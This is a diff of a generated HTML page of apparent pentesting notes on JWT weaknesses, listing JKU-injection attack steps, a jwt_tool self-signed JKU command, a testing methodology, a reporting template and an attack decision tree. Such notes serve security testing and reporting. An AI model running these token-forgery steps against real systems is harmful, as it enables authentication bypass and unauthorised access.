+copyBtnbtn_9bd6d5c96aaf484087766389c599daa0.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# 1. Host malicious JWKS on attacker server\n# 2. Set jku in JWT header to attacker URL\n# 3. Sign token with attacker's private key\n# 4. Server fetches attacker's public key and verifies as valid\n\n# jwt_tool\npython3 jwt_tool.py <token> -X s   # self-signed JKU attack\n`);copyBtnbtn_9bd6d5c96aaf484087766389c599daa0.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_9bd6d5c96aaf484087766389c599daa0.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1337,9 +1319,9 @@ let res = copyTextToClipboard(`# 1. Host malicious JWKS on attacker server\n# 2.
 </div>
 </div>
 </div>
-<div id="outline-container-orga67ced5" class="outline-2">
-<h2 id="orga67ced5">Testing Methodology</h2>
-<div class="outline-text-2" id="text-orga67ced5">
+<div id="outline-container-org041a007" class="outline-2">
+<h2 id="org041a007">Testing Methodology</h2>
+<div class="outline-text-2" id="text-org041a007">
 <ol class="org-ol">
 <li>Identify JWT — check <code>Authorization: Bearer</code> headers, cookies,
 and response bodies in Burp Suite</li>
@@ -1355,9 +1337,9 @@ and response bodies in Burp Suite</li>
 </ol>
 </div>
 </div>
-<div id="outline-container-orgffeb016" class="outline-2">
-<h2 id="orgffeb016">Reporting Template</h2>
-<div class="outline-text-2" id="text-orgffeb016">
+<div id="outline-container-orgddacdc8" class="outline-2">
+<h2 id="orgddacdc8">Reporting Template</h2>
+<div class="outline-text-2" id="text-orgddacdc8">
 <p>
 <b>Classification:</b> Insecure Authentication Mechanism
 <b>CVSS (algorithm none / no verification):</b> AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N = 9.1 Critical
@@ -1387,9 +1369,9 @@ unsanitised to a database query or file path</li>
 </ul>
 </div>
 </div>
-<div id="outline-container-orgaea837d" class="outline-2">
-<h2 id="orgaea837d">Tools</h2>
-<div class="outline-text-2" id="text-orgaea837d">
+<div id="outline-container-org423dce1" class="outline-2">
+<h2 id="org423dce1">Tools</h2>
+<div class="outline-text-2" id="text-org423dce1">
 <ul class="org-ul">
 <li><b>jwt.io</b> — browser decoder/encoder; rapid token inspection</li>
 <li><b>jwt<sub>tool</sub></b> — dedicated JWT attack tool; automates all attack classes</li>
@@ -1399,10 +1381,10 @@ unsanitised to a database query or file path</li>
 </ul>
 </div>
 </div>
-<div id="outline-container-org1325954" class="outline-2">
-<h2 id="org1325954">Attack Decision Tree</h2>
-<div class="outline-text-2" id="text-org1325954">
-<pre class="example" id="org5bf8c0a">
+<div id="outline-container-org8006599" class="outline-2">
+<h2 id="org8006599">Attack Decision Tree</h2>
+<div class="outline-text-2" id="text-org8006599">
+<pre class="example" id="org3f89f27">
 JWT found in request
 │
 ├─ alg: none?
@@ -1426,20 +1408,6 @@ JWT found in request
 </div>
 </div>
 <div id="postamble" class="status">
-<div id='generated-footer' class='generated'><footer>
- <nav>
-<div class='separator'></div>
-<a class='nav-author'href='https://gregoryhugaerts.github.io' >
-gregoryhugaerts.github.io
-</a>
-<input id='nav-toggle-bot' class='nav-toggle' type='checkbox'>
-<label class='nav-button' for='nav-toggle-bot'><span/></label>
-<div class='separator menu-sep'></div>
-<ul class='nav-list'>
-</ul>
-</nav>
-</footer>
-</div>
 <script type="text/javascript">
 <!--/*--><![CDATA[/*><!--*/
 if (!document.cookie.split('; ').find(r => r.startsWith('mode'))) {
@@ -1447,7 +1415,6 @@ document.cookie = 'mode=dark'
 }
 document.cookie = 'light=modus-operandi-tinted'
 document.cookie = 'dark=modus-vivendi-tinted'
-document.cookie = 'options=collapsing:t__src-lang:t';
 /*
 ;; nice-org-html.js
 ;;==============================================================================
